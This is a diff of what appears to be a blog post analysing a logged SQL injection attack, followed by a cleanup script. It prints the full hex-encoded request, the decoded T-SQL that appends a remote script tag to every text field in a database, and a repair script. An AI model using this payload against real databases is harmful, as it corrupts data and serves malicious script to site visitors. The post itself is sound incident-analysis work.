@@ -13,25 +13,44 @@ I had one such of these clients this week where their database had hundreds and 
 
 In the server log files. I noticed this request was coming in for every script several times a day. Looks like it just wanders the internet hoping that that id=2 in the query string won't be escaped in the code.
 
-[source,php]
+[source,text]
 ----
- 
+GET script.asp?id=2 ;DECLARE%20@S%20CHAR(4000);SET%20@S=CAST(0x4445434c415245204054207661726368617228323535292c40432076617263686172283430303029204445434c415245205461626c655f437572736f7220435552534f5220464f522073656c65637420612e6e616d652c622e6e616d652066726f6d207379736f626a6563747320612c737973636f6c756d6e73206220776865726520612e69643d622e696420616e6420612e78747970653d27752720616e642028622e78747970653d3939206f7220622e78747970653d3335206f7220622e78747970653d323331206f7220622e78747970653d31363729204f50454e205461626c655f437572736f72204645544348204e4558542046524f4d20205461626c655f437572736f7220494e544f2040542c4043205748494c4528404046455443485f5354415455533d302920424547494e20657865632827757064617465205b272b40542b275d20736574205b272b40432b275d3d2727223e3c2f7469746c653e3c736372697074207372633d22687474703a2f2f7777772e776972656c7573742e636f6d2f626164646965732d7363726970742e6a73223e3c2f7363726970743e3c212d2d27272b5b272b40432b275d20776865726520272b40432b27206e6f74206c696b6520272725223e3c2f7469746c653e3c736372697074207372633d22687474703a2f2f7777772e776972656c7573742e636f6d2f626164646965732d7363726970742e6a73223e3c2f7363726970743e3c212d2d272727294645544348204e4558542046524f4d20205461626c655f437572736f7220494e544f2040542c404320454e4420434c4f5345205461626c655f437572736f72204445414c4c4f43415445205461626c655f437572736f7220%20AS%20CHAR(4000));EXEC(@S); 80 - 121.18.89.190 HTTP/1.1 Mozilla/4.0+(compatible;+MSIE+6.0;+Windows+NT+5.1;+SV1) - - www.wirelust.com 200 0 0 14827 1516 9781
 ----
 
 If the id isn't escaped, as it wasn't in this situation, a query like this will hit your SQL server:
 
-[source,tsql]
+[source,sql]
 ----
- 
+SELECT *
+FROM SomeTable
+WHERE id=2;DECLARE @S CHAR(4000)
+SET @S=CAST(0x4445434c415245204054207661726368617228323535292c40432076617263686172283430303029204445434c415245205461626c655f437572736f7220435552534f5220464f522073656c65637420612e6e616d652c622e6e616d652066726f6d207379736f626a6563747320612c737973636f6c756d6e73206220776865726520612e69643d622e696420616e6420612e78747970653d27752720616e642028622e78747970653d3939206f7220622e78747970653d3335206f7220622e78747970653d323331206f7220622e78747970653d31363729204f50454e205461626c655f437572736f72204645544348204e4558542046524f4d20205461626c655f437572736f7220494e544f2040542c4043205748494c4528404046455443485f5354415455533d302920424547494e20657865632827757064617465205b272b40542b275d20736574205b272b40432b275d3d2727223e3c2f7469746c653e3c736372697074207372633d22687474703a2f2f7777772e776972656c7573742e636f6d2f626164646965732d7363726970742e6a73223e3c2f7363726970743e3c212d2d27272b5b272b40432b275d20776865726520272b40432b27206e6f74206c696b6520272725223e3c2f7469746c653e3c736372697074207372633d22687474703a2f2f7777772e776972656c7573742e636f6d2f626164646965732d7363726970742e6a73223e3c2f7363726970743e3c212d2d272727294645544348204e4558542046524f4d20205461626c655f437572736f7220494e544f2040542c404320454e4420434c4f5345205461626c655f437572736f72204445414c4c4f43415445205461626c655f437572736f7220 AS CHAR(4000));
+EXEC(@S);
 ----
 
 hmm. okay. so what is it executing as the value of @S? +
 If you change the statement from EXEC(@S) to PRINT(@S) you get this: +
 Warning: *Do not run this on your server, it will mess up ALL of your data*
 
-[source,tsql]
+[source,sql]
 ----
-'u''update ['+@T+'] set ['+@C+']=''"></title><script src="/baddies-script.js"></script><!--''+['+@C+'] where '+@C+' not like ''%"></title><script src="/baddies-script.js"></script><!--'''
+DECLARE @T VARCHAR(255),@C VARCHAR(4000)
+DECLARE Table_Cursor CURSOR FOR 
+	SELECT a.name,b.name
+	FROM sysobjects a,syscolumns b
+	WHERE a.id=b.id
+	and a.xtype='u'
+	and (b.xtype=99 or b.xtype=35 or b.xtype=231 or b.xtype=167)
+ 
+OPEN Table_Cursor
+FETCH NEXT FROM  Table_Cursor INTO @T,@C
+WHILE(@@FETCH_STATUS=0) BEGIN
+	EXEC('update ['+@T+'] set ['+@C+']=''"></title><script src="http://www.wirelust.com/baddies-script.js"></script><!--''+['+@C+'] where '+@C+' not like ''%"></title><script src="http://www.wirelust.com/baddies-script.js"></script><!--''')
+	FETCH NEXT FROM  Table_Cursor INTO @T,@C 
+END 
+CLOSE Table_Cursor
+DEALLOCATE Table_Cursor
 ----
 
 I thought this code was pretty clever. It selects a cursor that contains every varchar and text field in every table on the database, then loops over the cursor and issues an update command to append their bad script to the end of the data in each field.
@@ -40,8 +59,25 @@ Luckily, it is in their best interest to leave your data in place and just place
 
 Since all of the original data is still in the database, I was able to tweak their code a little bit to write a script to fix the data:
 
-[source,tsql]
+[source,sql]
 ----
-'u''update ['+@T+'] set ['+@C+']=Replace(['+@C+'], ''<script src="/baddies-script.js"></script>'', '''') where '+@C+' like ''%<script src="/baddies-script.js"></script>%'''-- exec(@SQL)
- 
+DECLARE @T VARCHAR(255), @C VARCHAR(4000), @SQL VARCHAR(5000)
+DECLARE Table_Cursor CURSOR FOR 
+	SELECT a.name,b.name
+	FROM sysobjects a,syscolumns b
+	WHERE a.id=b.id
+	and a.xtype='u'
+	and (b.xtype=99 or b.xtype=35 or b.xtype=231 or b.xtype=167)
+ 
+OPEN Table_Cursor 
+FETCH NEXT FROM  Table_Cursor INTO @T,@C 
+	WHILE(@@FETCH_STATUS=0) 
+	BEGIN 
+		SET @SQL = 'update ['+@T+'] set ['+@C+']=Replace(['+@C+'], ''<script src="http://www.wirelust.com/baddies-script.js"></script>'', '''') where '+@C+' like ''%<script src="http://www.wirelust.com/baddies-script.js"></script>%'''
+		PRINT @SQL
+		-- exec(@SQL)
+		FETCH NEXT FROM  Table_Cursor INTO @T,@C
+	END 
+CLOSE Table_Cursor
+DEALLOCATE Table_Cursor
 ----
